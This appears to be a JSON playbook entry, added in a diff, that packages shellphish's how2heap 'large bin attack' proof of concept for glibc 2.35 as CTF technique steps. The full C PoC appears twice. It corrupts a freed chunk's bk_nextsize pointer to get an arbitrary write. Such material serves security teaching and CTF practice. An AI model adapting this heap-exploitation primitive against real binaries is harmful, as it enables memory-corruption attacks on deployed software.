@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-5fa83db0fb46",
+  "technique_id": "TECH-AD4CEE458BA87006",
+  "name": "Large Bin Attack — how2heap glibc 2.35",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "heap",
+  "platform": "how2heap glibc 2.35",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "A revisit to large bin attack for after glibc2.30 Relevant code snippet : if ((unsigned long) (size) < (unsigned long) chunksize_nomask (bck->bk)){ fwd = bck; bck = bck->bk; victim->fd_nextsize = fwd->fd; victim->bk_nextsize = fwd->fd->bk_nextsize; fwd->fd->bk_nextsize = victim->bk_nextsize->fd_nextsize = victim; }",
+  "concept": "A revisit to large bin attack for after glibc2.30 Relevant code snippet : if ((unsigned long) (size) < (unsigned long) chunksize_nomask (bck->bk)){ fwd = bck; bck = bck->bk; victim->fd_nextsize = fwd->fd; victim->bk_nextsize = fwd->fd->bk_nextsize; fwd->fd->bk_nextsize = victim->bk_nextsize->fd_nextsize = victim; }",
+  "objective": "Understand and adapt the Large Bin Attack — how2heap glibc 2.35 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: Large Bin Attack — how2heap glibc 2.35.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/large_bin_attack.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.35/large_bin_attack.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/large_bin_attack.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/large_bin_attack.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:30:01.967170+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "A revisit to large bin attack for after glibc2.30 Relevant code snippet : if ((unsigned long) (size) < (unsigned long) chunksize_nomask (bck->bk)){ fwd = bck; bck = bck->bk; victim->fd_nextsize = fwd->fd; victim->bk_nextsize = fwd->fd->bk_nextsize; fwd->fd->bk_nextsize = victim->bk_nextsize->fd_nextsize = victim; }",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo large_bin_attack.c && ./demo",
+      "code": "#include<stdio.h>\n#include<stdlib.h>\n#include<assert.h>\n\n/*\n\nA revisit to large bin attack for after glibc2.30\n\nRelevant code snippet :\n\n\tif ((unsigned long) (size) < (unsigned long) chunksize_nomask (bck->bk)){\n\t\tfwd = bck;\n\t\tbck = bck->bk;\n\t\tvictim->fd_nextsize = fwd->fd;\n\t\tvictim->bk_nextsize = fwd->fd->bk_nextsize;\n\t\tfwd->fd->bk_nextsize = victim->bk_nextsize->fd_nextsize = victim;\n\t}\n\n\n*/\n\nint main(){\n  /*Disable IO buffering to prevent stream from interfering with heap*/\n  setvbuf(stdin,NULL,_IONBF,0);\n  setvbuf(stdout,NULL,_IONBF,0);\n  setvbuf(stderr,NULL,_IONBF,0);\n\n  printf(\"\\n\\n\");\n  printf(\"Since glibc2.30, two new checks have been enforced on large bin chunk insertion\\n\\n\");\n  printf(\"Check 1 : \\n\");\n  printf(\">    if (__glibc_unlikely (fwd->bk_nextsize->fd_nextsize != fwd))\\n\");\n  printf(\">        malloc_printerr (\\\"malloc(): largebin double linked list corrupted (nextsize)\\\");\\n\");\n  printf(\"Check 2 : \\n\");\n  printf(\">    if (bck->fd != fwd)\\n\");\n  printf(\">        malloc_printerr (\\\"malloc(): largebin double linked list corrupted (bk)\\\");\\n\\n\");\n  printf(\"This prevents the traditional large bin attack\\n\");\n  printf(\"However, there is still one possible path to trigger large bin attack. The PoC is shown below : \\n\\n\");\n  \n  printf(\"====================================================================\\n\\n\");\n\n  size_t target = 0;\n  printf(\"Here is the target we want to overwrite (%p) : %lu\\n\\n\",&target,target);\n  size_t *p1 = malloc(0x428);\n  printf(\"First, we allocate a large chunk [p1] (%p)\\n\",p1-2);\n  size_t *g1 = malloc(0x18);\n  printf(\"And another chunk to prevent consolidate\\n\");\n\n  printf(\"\\n\");\n\n  size_t *p2 = malloc(0x418);\n  printf(\"We also allocate a second large chunk [p2]  (%p).\\n\",p2-2);\n  printf(\"This chunk should be smaller than [p1] and belong to the same large bin.\\n\");\n  size_t *g2 = malloc(0x18);\n  printf(\"Once again, allocate a guard chunk to prevent consolidate\\n\");\n\n  printf(\"\\n\");\n\n  free(p1);\n  printf(\"Free the larger of the two --> [p1] (%p)\\n\",p1-2);\n  size_t *g3 = malloc(0x438);\n  printf(\"Allocate a chunk larger than [p1] to insert [p1] into large bin\\n\");\n\n  printf(\"\\n\");\n\n  free(p2);\n  printf(\"Free the smaller of the two --> [p2] (%p)\\n\",p2-2);\n  printf(\"At this point, we have one chunk in large bin [p1] (%p),\\n\",p1-2);\n  printf(\"               and one chunk in unsorted bin [p2] (%p)\\n\",p2-2);\n\n  printf(\"\\n\");\n\n  p1[3] = (size_t)((&target)-4);\n  printf(\"Now modify the p1->bk_nextsize to [target-0x20] (%p)\\n\",(&target)-4);\n\n  printf(\"\\n\");\n\n  size_t *g4 = malloc(0x438);\n  printf(\"Finally, allocate another chunk larger than [p2] (%p) to place [p2] (%p) into large bin\\n\", p2-2, p2-2);\n  printf(\"Since glibc does not check chunk->bk_nextsize if the new inserted chunk is smaller than smallest,\\n\");\n  printf(\"  the modified p1->bk_nextsize does not trigger any error\\n\");\n  printf(\"Upon inserting [p2] (%p) into largebin, [p1](%p)->bk_nextsize->fd_nextsize is overwritten to address of [p2] (%p)\\n\", p2-2, p1-2, p2-2);\n\n  printf(\"\\n\");\n\n  printf(\"In our case here, target is now overwritten to address of [p2] (%p), [target] (%p)\\n\", p2-2, (void *)target);\n  printf(\"Target (%p) : %p\\n\",&target,(size_t*)target);\n\n  printf(\"\\n\");\n  printf(\"====================================================================\\n\\n\");\n\n  assert((size_t)(p2-2) == target);\n\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "A revisit to large bin attack for after glibc2.30 Relevant code snippet : if ((unsigned long) (size) < (unsigned long) chunksize_nomask (bck->bk)){ fwd = bck; bck = bck->bk; victim->fd_nextsize = fwd->fd; victim->bk_nextsize = fwd->fd->bk_nextsize; fwd->fd->bk_nextsize = victim->bk_nextsize->fd_nextsize = victim; }",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo large_bin_attack.c && ./demo",
+      "code": "#include<stdio.h>\n#include<stdlib.h>\n#include<assert.h>\n\n/*\n\nA revisit to large bin attack for after glibc2.30\n\nRelevant code snippet :\n\n\tif ((unsigned long) (size) < (unsigned long) chunksize_nomask (bck->bk)){\n\t\tfwd = bck;\n\t\tbck = bck->bk;\n\t\tvictim->fd_nextsize = fwd->fd;\n\t\tvictim->bk_nextsize = fwd->fd->bk_nextsize;\n\t\tfwd->fd->bk_nextsize = victim->bk_nextsize->fd_nextsize = victim;\n\t}\n\n\n*/\n\nint main(){\n  /*Disable IO buffering to prevent stream from interfering with heap*/\n  setvbuf(stdin,NULL,_IONBF,0);\n  setvbuf(stdout,NULL,_IONBF,0);\n  setvbuf(stderr,NULL,_IONBF,0);\n\n  printf(\"\\n\\n\");\n  printf(\"Since glibc2.30, two new checks have been enforced on large bin chunk insertion\\n\\n\");\n  printf(\"Check 1 : \\n\");\n  printf(\">    if (__glibc_unlikely (fwd->bk_nextsize->fd_nextsize != fwd))\\n\");\n  printf(\">        malloc_printerr (\\\"malloc(): largebin double linked list corrupted (nextsize)\\\");\\n\");\n  printf(\"Check 2 : \\n\");\n  printf(\">    if (bck->fd != fwd)\\n\");\n  printf(\">        malloc_printerr (\\\"malloc(): largebin double linked list corrupted (bk)\\\");\\n\\n\");\n  printf(\"This prevents the traditional large bin attack\\n\");\n  printf(\"However, there is still one possible path to trigger large bin attack. The PoC is shown below : \\n\\n\");\n  \n  printf(\"====================================================================\\n\\n\");\n\n  size_t target = 0;\n  printf(\"Here is the target we want to overwrite (%p) : %lu\\n\\n\",&target,target);\n  size_t *p1 = malloc(0x428);\n  printf(\"First, we allocate a large chunk [p1] (%p)\\n\",p1-2);\n  size_t *g1 = malloc(0x18);\n  printf(\"And another chunk to prevent consolidate\\n\");\n\n  printf(\"\\n\");\n\n  size_t *p2 = malloc(0x418);\n  printf(\"We also allocate a second large chunk [p2]  (%p).\\n\",p2-2);\n  printf(\"This chunk should be smaller than [p1] and belong to the same large bin.\\n\");\n  size_t *g2 = malloc(0x18);\n  printf(\"Once again, allocate a guard chunk to prevent consolidate\\n\");\n\n  printf(\"\\n\");\n\n  free(p1);\n  printf(\"Free the larger of the two --> [p1] (%p)\\n\",p1-2);\n  size_t *g3 = malloc(0x438);\n  printf(\"Allocate a chunk larger than [p1] to insert [p1] into large bin\\n\");\n\n  printf(\"\\n\");\n\n  free(p2);\n  printf(\"Free the smaller of the two --> [p2] (%p)\\n\",p2-2);\n  printf(\"At this point, we have one chunk in large bin [p1] (%p),\\n\",p1-2);\n  printf(\"               and one chunk in unsorted bin [p2] (%p)\\n\",p2-2);\n\n  printf(\"\\n\");\n\n  p1[3] = (size_t)((&target)-4);\n  printf(\"Now modify the p1->bk_nextsize to [target-0x20] (%p)\\n\",(&target)-4);\n\n  printf(\"\\n\");\n\n  size_t *g4 = malloc(0x438);\n  printf(\"Finally, allocate another chunk larger than [p2] (%p) to place [p2] (%p) into large bin\\n\", p2-2, p2-2);\n  printf(\"Since glibc does not check chunk->bk_nextsize if the new inserted chunk is smaller than smallest,\\n\");\n  printf(\"  the modified p1->bk_nextsize does not trigger any error\\n\");\n  printf(\"Upon inserting [p2] (%p) into largebin, [p1](%p)->bk_nextsize->fd_nextsize is overwritten to address of [p2] (%p)\\n\", p2-2, p1-2, p2-2);\n\n  printf(\"\\n\");\n\n  printf(\"In our case here, target is now overwritten to address of [p2] (%p), [target] (%p)\\n\", p2-2, (void *)target);\n  printf(\"Target (%p) : %p\\n\",&target,(size_t*)target);\n\n  printf(\"\\n\");\n  printf(\"====================================================================\\n\\n\");\n\n  assert((size_t)(p2-2) == target);\n\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:30:01.967202+00:00",
+  "updated_at": "2026-11-27T17:30:01.967203+00:00"
+}
